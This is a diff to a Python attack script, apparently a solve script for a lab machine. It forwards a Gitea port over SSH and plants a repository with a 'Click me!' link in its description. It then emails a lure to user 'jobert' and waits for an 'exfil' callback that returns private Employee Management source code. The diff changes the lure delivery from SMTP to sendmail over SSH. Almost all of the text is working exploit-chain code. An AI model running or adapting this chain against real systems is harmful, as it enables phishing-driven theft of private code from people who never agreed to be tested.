@@ -4,12 +4,10 @@ import base64
 import hashlib
 import os
 import re
-import smtplib
 import socket
 import subprocess
 import threading
 import time
-from email.message import EmailMessage
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from urllib.parse import parse_qs, urlparse
 
@@ -173,11 +171,9 @@ def main():
             "-o", "PreferredAuthentications=password",
             "-o", "PubkeyAuthentication=no",
             "-L", "3000:127.0.0.1:3000",
-            "-L", "2525:127.0.0.1:25",
             "axel@" + HOST,
         ], stdout=subprocess.DEVNULL, stderr=subprocess.PIPE, text=True)
         wait_port(3000)
-        wait_port(2525)
 
         description = '<a href="' + GITEA_HREF + '">Click me!</a>'
         gitea = requests.Session()
@@ -192,14 +188,11 @@ def main():
         if created.status_code != 201:
             raise RuntimeError("Gitea repository creation failed: " + created.text[:500])
 
-        mail = EmailMessage()
-        mail["To"] = "jobert@localhost"
-        mail["From"] = "axel@localhost"
-        mail["Subject"] = "New project"
-        mail.set_content("Please review this repository: http://localhost:3000/axel/POC")
-        with smtplib.SMTP("127.0.0.1", 2525, timeout=20) as smtp:
-            smtp.send_message(mail)
-        print("PASS: SSH local forwarding, Gitea repository and SMTP delivery")
+        mail_body = base64.b64encode(
+            b"From: axel@localhost\nSubject: New project\n\nPlease review this repository: http://localhost:3000/axel/POC\n"
+        ).decode()
+        ssh("axel", AXEL, "printf '%s' '" + mail_body + "' | base64 -d | /usr/sbin/sendmail jobert@localhost")
+        print("PASS: SSH local forwarding, Gitea repository and local sendmail delivery")
 
         wait_for(lambda: bool(event("exfil")), "private Employee Management source callback", 150)
         source = base64.b64decode(event("exfil")).decode("utf-8", "replace")
